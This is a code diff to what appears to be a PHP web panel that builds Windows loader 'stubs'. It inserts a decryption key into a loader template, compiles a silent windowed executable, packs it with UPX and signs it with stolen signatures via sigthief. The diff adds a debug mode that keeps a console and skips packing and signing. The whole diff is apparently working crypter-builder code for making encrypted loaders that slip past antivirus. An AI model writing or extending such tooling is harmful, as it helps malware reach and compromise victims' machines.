@@ -587,6 +587,7 @@ if (isset($_POST['dlstub'])) {
             dashboard\primary\error("Failed to read the loader file.");
             exit;
         }
+        SaveToFile("Loader source: " . basename($loaderFile) . " size=" . strlen($originalContents) . " md5=" . md5($originalContents));
         
         // Replace decryption key placeholder
         $modifiedContents = str_replace('DECRYPTION_KEY_PLACEHOLDER', $decryptionKey, $originalContents);
@@ -717,7 +718,11 @@ if (isset($_POST['dlstub'])) {
         $mingwLib = $mingwSysroot . '/lib';
         
         $resourceFileEscaped = $resourceObj ? escapeshellarg($resourceObj) : "";
-        $command = "$compiler -std=c++17 -O2 -s -static -mwindows -DUNICODE -D_UNICODE -I" . escapeshellarg($mingwInclude) . " -L" . escapeshellarg($mingwLib) . " -o $outputFileEscaped $inputFile $resourceFileEscaped 2>&1";
+        // MinGW ignores #pragma comment(linker, "/SUBSYSTEM:..."), so the subsystem
+        // must come from the driver: debug builds get a real console, release stays silent.
+        $subsystemFlag = $DEBUG_MODE ? '-mconsole' : '-mwindows';
+        SaveToFile("Subsystem flag: $subsystemFlag");
+        $command = "$compiler -std=c++17 -O2 -s -static $subsystemFlag -DUNICODE -D_UNICODE -I" . escapeshellarg($mingwInclude) . " -L" . escapeshellarg($mingwLib) . " -o $outputFileEscaped $inputFile $resourceFileEscaped 2>&1";
         
         exec($command, $output, $returnVar);
         
@@ -818,8 +823,12 @@ if (isset($_POST['dlstub'])) {
         $upxPath = trim(shell_exec("which upx 2>/dev/null"));
         $originalSize = file_exists($outputFile) ? filesize($outputFile) : 0;
         
-        // UPX Compression Based on User Config
+        // UPX Compression Based on User Config. Skipped in debug mode so the
+        // shipped test exe carries no packer between the loader and the disk.
         if (!empty($upxPath) && file_exists($upxPath) && file_exists($outputFile)) {
+            if ($DEBUG_MODE) {
+                SaveToFile("UPX SKIPPED (debug mode) - exe shipped unpacked, size: $originalSize bytes");
+            } else {
             SaveToFile("UPX found at: $upxPath");
             SaveToFile("Original file size: $originalSize bytes");
             
@@ -830,6 +839,7 @@ if (isset($_POST['dlstub'])) {
             
             $upxOutputStr = implode("\n", $upxOutput);
             if ($upxReturnVar === 0) {
+                clearstatcache(true, $outputFile);
                 $compressedSize = filesize($outputFile);
                 $compressionRatio = $originalSize > 0 ? (1 - ($compressedSize / $originalSize)) * 100 : 0;
                 SaveToFile("UPX compression successful. Compressed size: $compressedSize bytes (reduced by " . number_format($compressionRatio, 2) . "%)");
@@ -837,6 +847,7 @@ if (isset($_POST['dlstub'])) {
                 SaveToFile("UPX compression failed or skipped. Return code: $upxReturnVar");
                 SaveToFile("UPX output: $upxOutputStr");
                 // Continue anyway - send uncompressed file
+            }
             }
         } else {
             SaveToFile("UPX not found or file doesn't exist. Skipping compression.");
@@ -846,7 +857,9 @@ if (isset($_POST['dlstub'])) {
         }
 
         // Sign the Main Stub if signature exists AND sign_stub is enabled
-        if ($config['sign_stub'] == 1 && !empty($config['signature_sigthief'])) {
+        if ($DEBUG_MODE) {
+            SaveToFile("Signing SKIPPED (debug mode) - test exe unsigned");
+        } elseif ($config['sign_stub'] == 1 && !empty($config['signature_sigthief'])) {
             SaveToFile("Attempting to sign Main Stub...");
             if (SignFileWithSigthief($outputFile, $config['signature_sigthief'])) {
                  SaveToFile("Main Stub signed successfully");
